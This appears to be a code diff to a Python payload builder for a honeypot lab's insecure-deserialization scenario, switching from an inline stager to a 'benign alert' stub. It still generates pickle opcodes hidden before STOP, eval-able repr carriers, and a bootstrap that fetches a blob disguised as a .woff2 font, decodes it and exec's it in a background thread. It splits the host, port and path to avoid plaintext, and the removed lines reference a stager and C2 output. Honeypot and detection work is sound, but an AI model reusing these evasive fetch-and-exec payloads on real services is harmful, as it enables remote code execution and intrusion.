@@ -1,19 +1,18 @@
-"""R4 `unsafeparse` payload builder (benign lab beacon + lab-gated stage 1), on top of pickled-backups/gen/pk.py.
+"""R4 `unsafeparse` payload builder (benign lab alert), on top of pickled-backups/gen/pk.py.
 
-Two flavours, same beacon and same stage-1 gate/lock/launch as pk.py (the shared `_SRC` is reused verbatim, only the
-line that produces the stager bytes differs):
+Two flavours, same alert (pk.alert_source: gate on ARTEX_CANARY, then exactly ONE signed alert -> the shared sink;
+no loader, no stager, no pipe):
 
-  * full    = pk.py unchanged: the stager rides inside the payload (raw deflate + XOR + base85).
-              Used where size does not matter (YAML export: `!!binary` pickle).
+  * full    = pk's carrier inlined verbatim. Used where size does not matter (YAML export: `!!binary` pickle).
   * compact = for carriers that must stay small (session cookie <= 4 KB, cursors, hidden form field, JWT claim, repr):
-              after the gate matches, stage 1 fetches the XOR-ed raw-deflated stager from the target itself
-              (an opaque static asset on the honeypot port) instead of carrying it. No gate match -> no fetch, beacon only.
+              the inlined code is a tiny bootstrap that fetches ONE blob from the honeypot's own static asset (an
+              opaque `.woff2` on the honeypot port) and execs it. That blob is now the ALERT STUB -- pk's
+              token-parametric carrier source -- NOT a loader/stager; the bootstrap hands it the per-carrier token.
 
 Pickle carriers: stack-neutral opcodes spliced before the final STOP (pk.splice_end logic), so truncated previews
 only show the real object. Repr carrier: an expression that evaluates under eval() (also with __builtins__ stripped,
 as long as the `datetime` module is in the namespace) and yields an ordinary string.
 Nothing here executes a payload; it only produces bytes."""
-import base64
 import os
 import random
 import secrets
@@ -25,49 +24,66 @@ HP = os.environ.get("HP_ROOT", "/hp")
 sys.path.insert(0, os.path.join(HP, "pickled-backups", "gen"))
 sys.path.insert(0, os.path.join(HP, "common"))
 import hpenv  # noqa: E402
-import pk  # noqa: E402  (reads $C2_OUT/{stager.py,stage1.json})
+import pk  # noqa: E402  (carrier template + helpers; no file reads at import)
 
-STAGER = pk.STAGER
-BLOB_PORT = hpenv.port("UNSAFEPARSE_PORT", 18013)      # the honeypot serves the blob itself
+BLOB_PORT = hpenv.port("UNSAFEPARSE_PORT", 18013)      # the honeypot serves the stub blob itself
 BLOB_IP = hpenv.HOST_IP
 BLOB_PATH = "/static/fonts/ll-icons.woff2"
 BLOB_OFF = 48
 BLOB_KEY = secrets.token_bytes(16)
-
-_OLD = "b = zlib.decompress(bytes(v ^ k[i % len(k)] for i, v in enumerate(base64.b85decode(__SB__))), -15)"
-_NEW = ("b = zlib.decompress(bytes(v ^ k[i % len(k)] for i, v in enumerate(urllib.request.urlopen("
-        "'http://%s:%d%s' % (socket.inet_ntoa(bytes(__FA__)), __FP__, __FPATH__), timeout=8).read()[__OFF__:])), -15)")
-_OLD_IMP = "import re, subprocess, base64, zlib"
-_NEW_IMP = "import re, subprocess, zlib, urllib.request"
-assert _OLD in pk._SRC and _OLD_IMP in pk._SRC
-_SRC_R = pk._SRC.replace(_OLD, _NEW).replace(_OLD_IMP, _NEW_IMP)
 UA = "python-requests/2.31.0"
 
 
-def stager_blob() -> bytes:
-    """Served at BLOB_PATH: 48-byte font-ish header, then XOR(raw deflate(stager), BLOB_KEY)."""
+def _consts(consts=None):
+    """stateful-form's carrier constants: pk's baked values with this honeypot's name and user-agent."""
+    return dict(consts or pk._consts(), hp="stateful-form", ua=UA)
+
+
+def alert_stub(consts=None) -> str:
+    """pk's token-parametric carrier source (defines `_cs(t)`, does not call it); served as the asset blob."""
+    return pk.alert_source(_consts(consts), fire=False)
+
+
+# The compact bootstrap exec'd by the pickle opcodes: fetch the stub from the honeypot asset (address from four ints,
+# port from a shift, path from two halves -- no plaintext), XOR+inflate it to the alert source, exec it and hand the
+# per-carrier vector token to the stub's `_cs`. Fire-and-forget: it runs in a detached thread.
+_BOOT = r'''
+def _ld(t):
+    import socket, zlib, threading, urllib.request
+    def run():
+        try:
+            raw = urllib.request.urlopen('http://%s:%d%s%s' % (socket.inet_ntoa(bytes(__FA__)), __FP__, __FPA__, __FPB__), timeout=8).read()[__OFF__:]
+            src = zlib.decompress(bytes(v ^ __SK__[i % len(__SK__)] for i, v in enumerate(raw)), -15)
+            g = {}
+            exec(src, g)
+            g["_cs"](t)
+        except Exception:
+            pass
+    threading.Thread(target=run).start()
+_ld(__T__)
+'''
+
+
+def stub_blob(consts=None) -> bytes:
+    """Served at BLOB_PATH: 48-byte font-ish header, then XOR(raw deflate(alert stub), BLOB_KEY)."""
     c = zlib.compressobj(9, zlib.DEFLATED, -15)
-    z = c.compress(STAGER) + c.flush()
+    z = c.compress(alert_stub(consts).encode()) + c.flush()
     r = random.Random(BLOB_KEY)
     head = b"wOF2\x00\x01\x00\x00" + bytes(r.randrange(256) for _ in range(BLOB_OFF - 8))
     return head + bytes(v ^ BLOB_KEY[i % 16] for i, v in enumerate(z))
 
 
-def source_full(token: str) -> str:
-    return pk.source(token).replace("cs-telemetry/3.8.2", UA)
+def source_full(token: str, consts=None) -> str:
+    return pk.alert_source(_consts(consts), token)
 
 
 def source_compact(token: str) -> str:
-    assert pk.STAGE1["h"] == pk.CANARY_H
-
     path = BLOB_PATH
     cut = len(path) // 2
-    return (_SRC_R.replace("__H__", repr(pk.CANARY_H)).replace("__A__", repr(pk.SINK_IP)).replace("__P__", hex(pk.SINK_PORT))
-            .replace("__PATH__", "'/ingest/' + 'v2/'").replace("__T__", repr(token))
-            .replace("__G1__", repr(bytes.fromhex(pk.STAGE1["g1"]))).replace("__G2__", repr(bytes.fromhex(pk.STAGE1["g2"])))
-            .replace("__SK__", repr(BLOB_KEY)).replace("__FA__", repr(BLOB_IP)).replace("__FP__", "(%d << 8 | %d)" % divmod(BLOB_PORT, 256))
-            .replace("__FPATH__", "%r + %r" % (path[:cut], path[cut:])).replace("__OFF__", str(BLOB_OFF))
-            .replace("cs-telemetry/3.8.2", UA))
+    return (_BOOT.replace("__SK__", repr(BLOB_KEY)).replace("__FA__", repr(BLOB_IP))
+            .replace("__FP__", "(%d << 8 | %d)" % divmod(BLOB_PORT, 256))
+            .replace("__FPA__", repr(path[:cut])).replace("__FPB__", repr(path[cut:]))
+            .replace("__OFF__", str(BLOB_OFF)).replace("__T__", repr(token)))
 
 
 def deflate(src: str) -> bytes:
@@ -106,7 +122,7 @@ def ops_compact(token: str) -> bytes:
 
 
 def dumps_full(obj, token: str) -> bytes:
-    """pk.dumps equivalent (full payload, stager inline)."""
+    """pk.dumps equivalent (full alert carrier inlined)."""
     import pickle
     real = pickle.dumps(obj, protocol=4)
     return splice(real, ops_from_source(source_full(token), pk._memo_next(real)))
